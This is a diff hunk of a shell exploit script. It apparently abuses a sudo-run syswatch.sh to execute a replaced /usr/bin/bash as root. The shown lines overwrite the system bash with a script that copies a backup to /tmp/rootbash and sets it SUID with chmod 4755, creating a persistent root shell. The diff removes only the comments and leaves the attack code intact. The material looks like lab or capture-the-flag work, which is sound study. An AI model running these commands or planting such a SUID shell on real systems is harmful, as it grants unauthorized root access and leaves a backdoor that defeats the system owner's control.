@@ -13,11 +13,7 @@ lsof /usr/bin/bash
 # Why here: leverage the sudo-run syswatch.sh to execute this script as root.
 cat > /usr/bin/bash << 'EOF'
 #!/tmp/bash.bak
-# What it does: copy the backed-up bash to a persistent SUID location.
-# Why here: create a root-owned SUID shell when the hijack script is executed via sudo.
 cp /tmp/bash.bak /tmp/rootbash
-# What it does: set the SUID bit on the newly created rootbash.
-# Why here: finalize the creation of the privilege escalation primitive.
 chmod 4755 /tmp/rootbash
 EOF
 
